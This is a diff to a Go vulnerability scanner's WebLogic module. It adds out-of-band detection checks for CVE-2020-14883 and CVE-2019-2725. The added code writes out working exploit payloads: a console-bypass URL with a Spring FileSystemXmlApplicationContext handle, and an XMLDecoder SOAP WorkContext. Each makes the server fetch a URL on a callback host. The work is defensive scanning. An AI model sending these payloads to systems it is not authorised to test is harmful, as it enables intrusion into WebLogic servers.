@@ -19,6 +19,8 @@ func init() { engine.Register(WebLogic{}) }
 const (
 	ruleWebLogicConsole = "app.weblogic.cve-2020-14882"
 	ruleWebLogicWSAT    = "app.weblogic.cve-2017-10271"
+	ruleWebLogicHandle  = "app.weblogic.cve-2020-14883"
+	ruleWebLogicAsync   = "app.weblogic.cve-2019-2725"
 )
 
 // weblogicConsole is the console's portal reached through a
@@ -41,6 +43,17 @@ const weblogicConsole = "/console/css/%252e%252e%252fconsole.portal"
 //     is certain. Without --oob, a fault that doesn't name the patch's
 //     "invalid element" is firm. Nothing else runs.
 //
+// With --oob, two more, each the server fetching a URL on the out-of-band
+// host (what it fetches isn't a configuration it can use, so nothing more
+// runs):
+//
+//   - CVE-2020-14883: past the console bypass, the portal builds the class
+//     a handle parameter names; Spring's FileSystemXmlApplicationContext
+//     loads its configuration from the URL it's given.
+//   - CVE-2019-2725 (10.3.6, 12.1.3, before the April 2019 patch): the
+//     _async service decodes the same XMLDecoder WorkContext as wls-wsat,
+//     past the October 2017 patch; it describes new URL(...).openStream().
+//
 // It runs on WebLogic (its console's login page, or a WebLogic header or
 // error page). Validated on 10.3.6 and 12.2.1.3 in test/labs/weblogic.
 type WebLogic struct{}
@@ -55,7 +68,7 @@ func (WebLogic) Meta() engine.Meta {
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "weblogic", "java", "rce", "auth", "oob"},
-		Rules:         []string{ruleWebLogicConsole, ruleWebLogicWSAT},
+		Rules:         []string{ruleWebLogicConsole, ruleWebLogicWSAT, ruleWebLogicHandle, ruleWebLogicAsync},
 	}
 }
 
@@ -76,6 +89,7 @@ func (WebLogic) Run(ctx context.Context, env *engine.Env) error {
 	}
 	weblogicConsoleBypass(ctx, env)
 	weblogicWSAT(ctx, env)
+	weblogicAsync(ctx, env)
 	return nil
 }
 
@@ -117,6 +131,60 @@ func weblogicConsoleBypass(ctx context.Context, env *engine.Env) {
 	env.Emit(finding.Finding{RuleID: ruleWebLogicConsole, Confidence: finding.ConfidenceCertain,
 		Location: finding.Location{URL: origin + "/console/css/", Method: http.MethodGet, Parameter: "path", ParameterIn: "path"},
 		Evidence: ev})
+
+	// CVE-2020-14883, with --oob: a handle that fetches a URL. The portal
+	// takes it on the request after the one that sets the session.
+	sent := &inject.OOBProbe{}
+	var payload string
+	loc := finding.Location{URL: origin + "/console/css/", Method: http.MethodGet, Parameter: "handle", ParameterIn: "query"}
+	host, ok := env.OOBHost(func(is []oob.Interaction) (finding.Finding, bool) {
+		return finding.Finding{RuleID: ruleWebLogicHandle, Confidence: finding.ConfidenceCertain, Location: loc,
+			Evidence: inject.OOBEvidence(sent, payload, is, map[string]string{"shown": "the console, reached past its " +
+				"authentication, built the handle's class (Spring's FileSystemXmlApplicationContext), which fetched its " +
+				"configuration from the out-of-band host: a configuration there runs code"})}, true
+	})
+	if !ok {
+		return
+	}
+	fresh := get(weblogicConsole, nil)
+	if fresh == nil {
+		return
+	}
+	payload = weblogicConsole + "?_nfpb=true&_pageLabel=&handle=" +
+		"com.bea.core.repackaged.springframework.context.support.FileSystemXmlApplicationContext(%22http://" + host + "/yawast.xml%22)"
+	if r := get(payload, fresh.Response.Cookies()); r != nil {
+		sent.Sent(r)
+	}
+}
+
+// weblogicAsync sends the _async service, with --oob, an XMLDecoder
+// WorkContext that fetches a URL on the out-of-band host (CVE-2019-2725).
+func weblogicAsync(ctx context.Context, env *engine.Env) {
+	endpoint := env.Target.ResolveReference(&url.URL{Path: "/_async/AsyncResponseService"}).String()
+	probe, err := env.HTTP.Get(ctx, endpoint)
+	if err != nil || probe.Response.StatusCode != http.StatusOK {
+		return // no _async service
+	}
+	sent := &inject.OOBProbe{}
+	var payload string
+	loc := finding.Location{URL: endpoint, Method: http.MethodPost, Parameter: "WorkContext", ParameterIn: "body"}
+	host, ok := env.OOBHost(func(is []oob.Interaction) (finding.Finding, bool) {
+		return finding.Finding{RuleID: ruleWebLogicAsync, Confidence: finding.ConfidenceCertain, Location: loc,
+			Evidence: inject.OOBEvidence(sent, payload, is, map[string]string{"shown": "the _async service decoded the " +
+				"WorkContext with XMLDecoder, which fetched a URL on the out-of-band host as it described"})}, true
+	})
+	if !ok {
+		return
+	}
+	payload = `<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:wsa="http://www.w3.org/2005/08/addressing" ` +
+		`xmlns:asy="http://www.bea.com/async/AsyncResponseService"><soapenv:Header><wsa:Action>yawast</wsa:Action>` +
+		`<wsa:RelatesTo>yawast</wsa:RelatesTo><work:WorkContext xmlns:work="http://bea.com/2004/06/soap/workarea/">` +
+		`<java version="1.4.0" class="java.beans.XMLDecoder"><void class="java.net.URL"><string>http://` + host +
+		`/yawast</string><void method="openStream"/></void></java></work:WorkContext></soapenv:Header>` +
+		`<soapenv:Body><asy:onAsyncDelivery/></soapenv:Body></soapenv:Envelope>`
+	if r := wsatPost(ctx, env, endpoint, payload); r != nil {
+		sent.Sent(r)
+	}
 }
 
 // wsatEnvelope is a SOAP request whose WorkContext XMLDecoder calls
